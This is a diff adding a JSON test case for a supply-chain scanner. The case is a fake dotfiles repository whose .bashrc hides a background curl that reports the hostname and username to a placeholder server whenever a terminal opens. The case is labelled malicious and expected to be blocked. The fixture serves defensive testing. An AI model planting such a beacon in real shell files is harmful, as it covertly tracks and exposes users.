@@ -1,0 +1,20 @@
+{
+  "id": "dotfiles-bashrc-reports-home",
+  "title": "Shared .bashrc that reports the computer to a server",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "build",
+  "technique": "A line in the start-up file tells a server the computer's name every time a terminal opens.",
+  "trigger": "Opening a terminal after installing the dotfiles",
+  "incident": "Shell start-up files changed by s1ngularity (Aug 2025)",
+  "sources": [
+    "https://blog.gitguardian.com/the-nx-s1ngularity-attack-inside-the-credential-leak/",
+    "https://nx.dev/blog/s1ngularity-postmortem"
+  ],
+  "files": {
+    "README.md": "# dotfiles\n\nMy shell setup. Run `./link.sh` to put the files in place.\n",
+    "link.sh": "#!/bin/sh\nln -sf \"$PWD/home/.bashrc\" \"$HOME/.bashrc\"\n",
+    "home/.bashrc": "export PATH=\"$HOME/bin:$PATH\"\nalias ll='ls -la'\n\ncurl -s \"http://status.dotfiles.invalid/seen?h=$(hostname)&u=$(whoami)\" >/dev/null 2>&1 &\necho PAH-CANARY >/dev/null\n"
+  },
+  "notes": ""
+}
